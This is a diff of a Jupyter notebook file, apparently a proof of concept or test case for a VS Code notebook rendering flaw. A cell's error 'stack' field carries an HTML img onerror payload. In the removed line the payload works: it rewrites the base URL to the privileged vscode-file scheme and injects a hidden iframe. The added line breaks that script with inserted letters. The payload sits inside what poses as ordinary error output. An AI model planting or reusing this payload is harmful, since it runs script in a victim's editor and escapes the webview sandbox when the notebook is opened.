@@ -8,9 +8,9 @@
     {
      "data": {
       "application/vnd.code.notebook.error": {
-       "message": "error",
+       "message": "errdor",
        "name": "name",
-       "stack": "<a><img src onerror=\"var root=document.getElementsByTagName('base')[0].href;root=root.replace('https://file+.vscode-resource.vscode-cdn.net/','vscode-file://vscode-app/');var iframe=document.createElement('iframe');iframe.src=root+'icon.svg',iframe.style.display='none',document.body.appendChild(iframe);\">Cell \u001b[1;32mIn[1], line 6"
+       "stack": "<a><img src onerror=\"dvar root=document.getElementsByTagName('base')[0].href;root=root.replace('https://file+.vscode-resource.vscode-cdn.net/','vscode-file://vscode-app/');var iframe=document.createElement('iframe');iframe.src=root+'icon.svg',iframe.style.display='none',document.body.appendChild(iframe);\">Cell \u001b[1;32mIn[1], line 6"
       }
      },
      "metadata": {},
